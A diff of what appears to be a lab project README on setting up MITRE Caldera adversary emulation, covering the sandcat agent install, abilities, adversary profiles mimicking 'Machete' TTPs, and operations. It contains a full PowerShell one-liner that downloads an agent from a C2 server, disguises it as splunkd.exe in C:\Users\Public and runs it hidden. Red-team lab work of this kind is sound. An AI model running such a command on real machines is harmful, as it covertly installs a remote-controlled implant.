@@ -23,7 +23,7 @@ Agent install is earily similar to wazuh:
 3. Choose which type of Caldera agent to install (sandcat)
 4. Configure the agent's contact to be the c2 server, which is mgmt01 (172.16.150.10) <br>
 Reference: https://readthedocs.org/projects/caldera/downloads/pdf/latest/\
-![image](https://user-images.githubusercontent.com/71150744/235331353-23d77ee8-38f0-4640-8f93-a7af90a165b7.png)
+<br>![image](https://user-images.githubusercontent.com/71150744/235331353-23d77ee8-38f0-4640-8f93-a7af90a165b7.png)
 
 
 On the client: 
@@ -33,7 +33,7 @@ On the client:
 $server="http://172.16.150.10:8888";$url="$server/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$wc.Headers.add("file","sandcat.go");$wc.Headers.add("gocat-extensions", "");$data=$wc.DownloadData($url);get-process | ? {$_.modules.filename -like "C:\Users\Public\splunkd.exe"} | stop-process -f;rm -force "C:\Users\Public\splunkd.exe" -ea ignore;[io.file]::WriteAllBytes("C:\Users\Public\splunkd.exe",$data) | Out-Null;Start-Process -FilePath C:\Users\Public\splunkd.exe -ArgumentList "-server $server -group red" -WindowStyle hidden;
 </pre>
 3. Done!
-![image](https://user-images.githubusercontent.com/71150744/235331283-2cbbf8d8-536f-43b9-b3ad-64ce74995f1f.png)
+<br>![image](https://user-images.githubusercontent.com/71150744/235331283-2cbbf8d8-536f-43b9-b3ad-64ce74995f1f.png)
 
 ## Abilities
 Abilities are the CMD/PowerShell/bash commands that will be run on the agents. Calerda comes with many, many pre-configured abilities. You can add your own custom abilities, or you can edit the pre-existing ones. In this case, we have edited some pre-configured abilities, as well as created our own. Our own abilities are denoted with the (Project) name.
@@ -41,8 +41,11 @@ Abilities are the CMD/PowerShell/bash commands that will be run on the agents. C
 ## Adversaries
 Once you have created your abilities, it is time to create an adversary profile. Abilities can be added to the adversary profile. The order of abilities can be changed here. Additionally, abilities can be edited here. We have created some "Machete TTP-X" adversaries to display certain TTPS from this threat actor.
 
+
 ## Operations
 The operations tab is where you manage your running emulations. You will create operations by selecting the desired adversary. Then, abilities will run as defined in the "Adversaries" tab. 
+<br>![image](https://user-images.githubusercontent.com/71150744/235331569-fe4d0d95-c324-44fa-b036-ce68e4d651f5.png)
+
 
 # TTP 1 masquereding built in system executable
 
